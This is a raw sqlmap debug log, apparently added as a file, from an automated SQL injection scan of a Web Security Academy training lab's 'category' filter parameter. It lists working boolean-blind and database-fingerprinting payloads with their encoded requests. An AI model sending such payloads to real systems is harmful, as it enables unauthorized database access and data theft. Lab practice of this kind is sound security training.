+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:59:14] [PAYLOAD] Gifts)) AND 5578=5578 AND ((1931=1931
+[12:59:14] [TRAFFIC OUT] HTTP request [#41]:
+GET /filter?category=Gifts%29%29%20AND%205578%3D5578%20AND%20%28%281931%3D1931 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:59:15] [PAYLOAD] Gifts))) AND 1497=1181 AND (((2715=2715
+[12:59:15] [TRAFFIC OUT] HTTP request [#42]:
+GET /filter?category=Gifts%29%29%29%20AND%201497%3D1181%20AND%20%28%28%282715%3D2715 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:59:15] [PAYLOAD] Gifts))) AND 5578=5578 AND (((3084=3084
+[12:59:15] [TRAFFIC OUT] HTTP request [#43]:
+GET /filter?category=Gifts%29%29%29%20AND%205578%3D5578%20AND%20%28%28%283084%3D3084 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:59:16] [PAYLOAD] Gifts AND 3640=7227
+[12:59:16] [TRAFFIC OUT] HTTP request [#44]:
+GET /filter?category=Gifts%20AND%203640%3D7227 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:59:17] [PAYLOAD] Gifts AND 5578=5578
+[12:59:17] [TRAFFIC OUT] HTTP request [#45]:
+GET /filter?category=Gifts%20AND%205578%3D5578 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:59:17] [PAYLOAD] Gifts AND 2840=4799-- VqCp
+[12:59:17] [TRAFFIC OUT] HTTP request [#46]:
+GET /filter?category=Gifts%20AND%202840%3D4799--%20VqCp HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:59:18] [PAYLOAD] Gifts AND 5578=5578-- Rseq
+[12:59:18] [TRAFFIC OUT] HTTP request [#47]:
+GET /filter?category=Gifts%20AND%205578%3D5578--%20Rseq HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:00] [DEBUG] SSL connection error occurred for 'PROTOCOL_TLSv1_2' ('ConnectionRefusedError: Connection refused')
+[13:00:04] [PAYLOAD] Gifts AND 4380=3360# hMWS
+[13:00:04] [TRAFFIC OUT] HTTP request [#48]:
+GET /filter?category=Gifts%20AND%204380%3D3360%23%20hMWS HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:05] [PAYLOAD] Gifts AND 5578=5578# hEhn
+[13:00:05] [TRAFFIC OUT] HTTP request [#49]:
+GET /filter?category=Gifts%20AND%205578%3D5578%23%20hEhn HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:06] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause' because the risk (3) is higher than the provided (2)
+[13:00:06] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (NOT)' because the risk (3) is higher than the provided (2)
+[13:00:06] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause (subquery - comment)'
+[13:00:06] [PAYLOAD] Gifts' AND 2362=(SELECT (CASE WHEN (2362=4663) THEN 2362 ELSE (SELECT 4663 UNION SELECT 4401) END))-- AWNr
+[13:00:06] [TRAFFIC OUT] HTTP request [#50]:
+GET /filter?category=Gifts%27%20AND%202362%3D%28SELECT%20%28CASE%20WHEN%20%282362%3D4663%29%20THEN%202362%20ELSE%20%28SELECT%204663%20UNION%20SELECT%204401%29%20END%29%29--%20AWNr HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:07] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:00:07] [PAYLOAD] Gifts' AND 9579=(SELECT (CASE WHEN (9579=9579) THEN 9579 ELSE (SELECT 8940 UNION SELECT 6660) END))-- trCk
+[13:00:07] [TRAFFIC OUT] HTTP request [#51]:
+GET /filter?category=Gifts%27%20AND%209579%3D%28SELECT%20%28CASE%20WHEN%20%289579%3D9579%29%20THEN%209579%20ELSE%20%28SELECT%208940%20UNION%20SELECT%206660%29%20END%29%29--%20trCk HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:08] [PAYLOAD] Gifts' AND 4751=(SELECT (CASE WHEN (4751=2541) THEN 4751 ELSE (SELECT 2541 UNION SELECT 6222) END))-- kJuT
+[13:00:08] [TRAFFIC OUT] HTTP request [#52]:
+GET /filter?category=Gifts%27%20AND%204751%3D%28SELECT%20%28CASE%20WHEN%20%284751%3D2541%29%20THEN%204751%20ELSE%20%28SELECT%202541%20UNION%20SELECT%206222%29%20END%29%29--%20kJuT HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:09] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:00:09] [INFO] GET parameter 'category' appears to be 'AND boolean-based blind - WHERE or HAVING clause (subquery - comment)' injectable (with --code=200)
+[13:00:09] [PAYLOAD] Gifts' AND 8710=(SELECT (CASE WHEN ((SELECT CVAR(NULL) FROM MSysAccessObjects) IS NULL) THEN 8710 ELSE (SELECT 3710 UNION SELECT 5266) END))%16
+[13:00:09] [TRAFFIC OUT] HTTP request [#53]:
+GET /filter?category=Gifts%27%20AND%208710%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20CVAR%28NULL%29%20FROM%20MSysAccessObjects%29%20IS%20NULL%29%20THEN%208710%20ELSE%20%28SELECT%203710%20UNION%20SELECT%205266%29%20END%29%29%16 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:09] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:00:09] [PAYLOAD] Gifts' AND 5417=(SELECT (CASE WHEN ((SELECT TDESENCRYPT(NULL,NULL)) IS NULL) THEN 5417 ELSE (SELECT 1713 UNION SELECT 1658) END))-- gSUV
+[13:00:09] [TRAFFIC OUT] HTTP request [#54]:
+GET /filter?category=Gifts%27%20AND%205417%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20TDESENCRYPT%28NULL%2CNULL%29%29%20IS%20NULL%29%20THEN%205417%20ELSE%20%28SELECT%201713%20UNION%20SELECT%201658%29%20END%29%29--%20gSUV HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:10] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:00:10] [PAYLOAD] Gifts' AND 2594=(SELECT (CASE WHEN ((SELECT %EXACT(NULL)) IS NULL) THEN 2594 ELSE (SELECT 1613 UNION SELECT 1950) END))-- XEZp
+[13:00:10] [TRAFFIC OUT] HTTP request [#55]:
+GET /filter?category=Gifts%27%20AND%202594%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20%25EXACT%28NULL%29%29%20IS%20NULL%29%20THEN%202594%20ELSE%20%28SELECT%201613%20UNION%20SELECT%201950%29%20END%29%29--%20XEZp HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:11] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:00:11] [PAYLOAD] Gifts' AND 1812=(SELECT (CASE WHEN ((SELECT halfMD5(NULL)) IS NULL) THEN 1812 ELSE (SELECT 2185 UNION SELECT 4725) END))-- zSyV
+[13:00:11] [TRAFFIC OUT] HTTP request [#56]:
+GET /filter?category=Gifts%27%20AND%201812%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20halfMD5%28NULL%29%29%20IS%20NULL%29%20THEN%201812%20ELSE%20%28SELECT%202185%20UNION%20SELECT%204725%29%20END%29%29--%20zSyV HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:12] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:00:12] [PAYLOAD] Gifts' AND 1327=(SELECT (CASE WHEN ((SELECT GEN_RANDOM_TEXT_UUID()~NULL) IS NULL) THEN 1327 ELSE (SELECT 1466 UNION SELECT 7825) END));--
+[13:00:12] [TRAFFIC OUT] HTTP request [#57]:
+GET /filter?category=Gifts%27%20AND%201327%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20GEN_RANDOM_TEXT_UUID%28%29~NULL%29%20IS%20NULL%29%20THEN%201327%20ELSE%20%28SELECT%201466%20UNION%20SELECT%207825%29%20END%29%29%3B-- HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:13] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:00:13] [PAYLOAD] Gifts' AND 7359=(SELECT (CASE WHEN ((SELECT (NULL SETEQ NULL)) IS NULL) THEN 7359 ELSE (SELECT 3441 UNION SELECT 3320) END))-- bfKm
+[13:00:13] [TRAFFIC OUT] HTTP request [#58]:
+GET /filter?category=Gifts%27%20AND%207359%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20%28NULL%20SETEQ%20NULL%29%29%20IS%20NULL%29%20THEN%207359%20ELSE%20%28SELECT%203441%20UNION%20SELECT%203320%29%20END%29%29--%20bfKm HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:14] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:00:14] [PAYLOAD] Gifts' AND 8015=(SELECT (CASE WHEN ((SELECT MULTIPLY_ALT(NULL,NULL) FROM SYSIBM.SYSDUMMY1) IS NULL) THEN 8015 ELSE (SELECT 8826 UNION SELECT 5730) END))-- aEBZ
+[13:00:14] [TRAFFIC OUT] HTTP request [#59]:
+GET /filter?category=Gifts%27%20AND%208015%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20MULTIPLY_ALT%28NULL%2CNULL%29%20FROM%20SYSIBM.SYSDUMMY1%29%20IS%20NULL%29%20THEN%208015%20ELSE%20%28SELECT%208826%20UNION%20SELECT%205730%29%20END%29%29--%20aEBZ HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:14] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:00:14] [PAYLOAD] Gifts' AND 6329=(SELECT (CASE WHEN ((SELECT NULLIF(USER,SESSION_USER) FROM SYSIBM.SYSDUMMY1) IS NULL) THEN 6329 ELSE (SELECT 2742 UNION SELECT 9405) END))--aa
+[13:00:14] [TRAFFIC OUT] HTTP request [#60]:
+GET /filter?category=Gifts%27%20AND%206329%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20NULLIF%28USER%2CSESSION_USER%29%20FROM%20SYSIBM.SYSDUMMY1%29%20IS%20NULL%29%20THEN%206329%20ELSE%20%28SELECT%202742%20UNION%20SELECT%209405%29%20END%29%29--aa HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:15] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:00:15] [PAYLOAD] Gifts' AND 3344=(SELECT (CASE WHEN ((SELECT NULLIFZERO(hashcode(NULL))) IS NULL) THEN 3344 ELSE (SELECT 5824 UNION SELECT 7949) END))-- jfcu
+[13:00:15] [TRAFFIC OUT] HTTP request [#61]:
+GET /filter?category=Gifts%27%20AND%203344%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20NULLIFZERO%28hashcode%28NULL%29%29%29%20IS%20NULL%29%20THEN%203344%20ELSE%20%28SELECT%205824%20UNION%20SELECT%207949%29%20END%29%29--%20jfcu HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:16] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:00:16] [PAYLOAD] Gifts' AND 4309=(SELECT (CASE WHEN ((SELECT 'bvKC' FROM RDB$DATABASE)='bvKC') THEN 4309 ELSE (SELECT 4231 UNION SELECT 7015) END))-- TYxU
+[13:00:16] [TRAFFIC OUT] HTTP request [#62]:
+GET /filter?category=Gifts%27%20AND%204309%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20%27bvKC%27%20FROM%20RDB%24DATABASE%29%3D%27bvKC%27%29%20THEN%204309%20ELSE%20%28SELECT%204231%20UNION%20SELECT%207015%29%20END%29%29--%20TYxU HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:17] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:00:17] [PAYLOAD] Gifts' AND 1475=(SELECT (CASE WHEN ((SELECT 'Wbwu' FROM INFORMATION_SCHEMA.IO_STATISTICS)='Wbwu') THEN 1475 ELSE (SELECT 3988 UNION SELECT 3455) END));--
+[13:00:17] [TRAFFIC OUT] HTTP request [#63]:
+GET /filter?category=Gifts%27%20AND%201475%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20%27Wbwu%27%20FROM%20INFORMATION_SCHEMA.IO_STATISTICS%29%3D%27Wbwu%27%29%20THEN%201475%20ELSE%20%28SELECT%203988%20UNION%20SELECT%203455%29%20END%29%29%3B-- HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:18] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:00:18] [PAYLOAD] Gifts' AND 7618=(SELECT (CASE WHEN ((SELECT STRINGTOUTF8(NULL)) IS NULL) THEN 7618 ELSE (SELECT 5449 UNION SELECT 7975) END))-- kpow
+[13:00:18] [TRAFFIC OUT] HTTP request [#64]:
+GET /filter?category=Gifts%27%20AND%207618%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20STRINGTOUTF8%28NULL%29%29%20IS%20NULL%29%20THEN%207618%20ELSE%20%28SELECT%205449%20UNION%20SELECT%207975%29%20END%29%29--%20kpow HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:19] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:00:19] [PAYLOAD] Gifts' AND 1629=(SELECT (CASE WHEN ((SELECT MAP(NULL,NULL,NULL,NULL,NULL) FROM DUMMY) IS NULL) THEN 1629 ELSE (SELECT 5363 UNION SELECT 4266) END))-- qoJw
+[13:00:19] [TRAFFIC OUT] HTTP request [#65]:
+GET /filter?category=Gifts%27%20AND%201629%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20MAP%28NULL%2CNULL%2CNULL%2CNULL%2CNULL%29%20FROM%20DUMMY%29%20IS%20NULL%29%20THEN%201629%20ELSE%20%28SELECT%205363%20UNION%20SELECT%204266%29%20END%29%29--%20qoJw HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:19] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:00:19] [PAYLOAD] Gifts' AND 7246=(SELECT (CASE WHEN ((SELECT CHAR(110)||CHAR(110)||CHAR(68)||CHAR(119) FROM INFORMATION_SCHEMA.SYSTEM_USERS)='nnDw') THEN 7246 ELSE (SELECT 6139 UNION SELECT 3017) END))-- jvJW
+[13:00:19] [TRAFFIC OUT] HTTP request [#66]:
+GET /filter?category=Gifts%27%20AND%207246%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20CHAR%28110%29%7C%7CCHAR%28110%29%7C%7CCHAR%2868%29%7C%7CCHAR%28119%29%20FROM%20INFORMATION_SCHEMA.SYSTEM_USERS%29%3D%27nnDw%27%29%20THEN%207246%20ELSE%20%28SELECT%206139%20UNION%20SELECT%203017%29%20END%29%29--%20jvJW HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:20] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:00:20] [PAYLOAD] Gifts' AND 1626=(SELECT (CASE WHEN ((SELECT 'hOny' FROM SYSMASTER:SYSDUAL)='hOny') THEN 1626 ELSE (SELECT 1712 UNION SELECT 6509) END))-- qTfb
+[13:00:20] [TRAFFIC OUT] HTTP request [#67]:
+GET /filter?category=Gifts%27%20AND%201626%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20%27hOny%27%20FROM%20SYSMASTER%3ASYSDUAL%29%3D%27hOny%27%29%20THEN%201626%20ELSE%20%28SELECT%201712%20UNION%20SELECT%206509%29%20END%29%29--%20qTfb HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:00:21] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:00:21] [PAYLOAD] Gifts' AND 2931=(SELECT (CASE WHEN ((SELECT ALPHA(NULL) FROM DUAL) IS NULL) THEN 2931 ELSE (SELECT 8743 UNION SELECT 4909) END))-- xidR
+[13:00:21] [TRAFFIC OUT] HTTP request [#68]:
+GET /filter?category=Gifts%27%20AND%202931%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20ALPHA%28NULL%29%20FROM%20DUAL%29%20IS%20NULL%29%20THEN%202931%20ELSE%20%28SELECT%208743%20UNION%20SELECT%204909%29%20END%29%29--%20xidR HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:01:03] [DEBUG] SSL connection error occurred for 'PROTOCOL_TLS_CLIENT' ('ConnectionRefusedError: Connection refused')
+[13:01:05] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:01:05] [PAYLOAD] Gifts' AND 6389=(SELECT (CASE WHEN ((SELECT TONUMBER(NULL)) IS NULL) THEN 6389 ELSE (SELECT 4967 UNION SELECT 4229) END));
+[13:01:05] [TRAFFIC OUT] HTTP request [#69]:
+GET /filter?category=Gifts%27%20AND%206389%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20TONUMBER%28NULL%29%29%20IS%20NULL%29%20THEN%206389%20ELSE%20%28SELECT%204967%20UNION%20SELECT%204229%29%20END%29%29%3B HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:01:06] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:01:06] [PAYLOAD] Gifts' AND 3305=(SELECT (CASE WHEN ((SELECT ASCII_CHAR(256) FROM SYSTEM.ONEROW) IS NULL) THEN 3305 ELSE (SELECT 8349 UNION SELECT 7527) END))-- HoFo
+[13:01:06] [TRAFFIC OUT] HTTP request [#70]:
+GET /filter?category=Gifts%27%20AND%203305%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20ASCII_CHAR%28256%29%20FROM%20SYSTEM.ONEROW%29%20IS%20NULL%29%20THEN%203305%20ELSE%20%28SELECT%208349%20UNION%20SELECT%207527%29%20END%29%29--%20HoFo HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:01:06] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:01:06] [PAYLOAD] Gifts' AND 5015=(SELECT (CASE WHEN ((SELECT CODE(NULL)) IS NULL) THEN 5015 ELSE (SELECT 4249 UNION SELECT 5799) END))-- xbsn
+[13:01:06] [TRAFFIC OUT] HTTP request [#71]:
+GET /filter?category=Gifts%27%20AND%205015%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20CODE%28NULL%29%29%20IS%20NULL%29%20THEN%205015%20ELSE%20%28SELECT%204249%20UNION%20SELECT%205799%29%20END%29%29--%20xbsn HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0adf00bc04571b9480d6627000e40052.web-security-academy.net/filter
+Cookie: session=1KtXuacmZUd1QfEJnyQtVTqENFpSxagO
+Host: 0adf00bc04571b9480d6627000e40052.web-security-academy.net
+Accept: */*
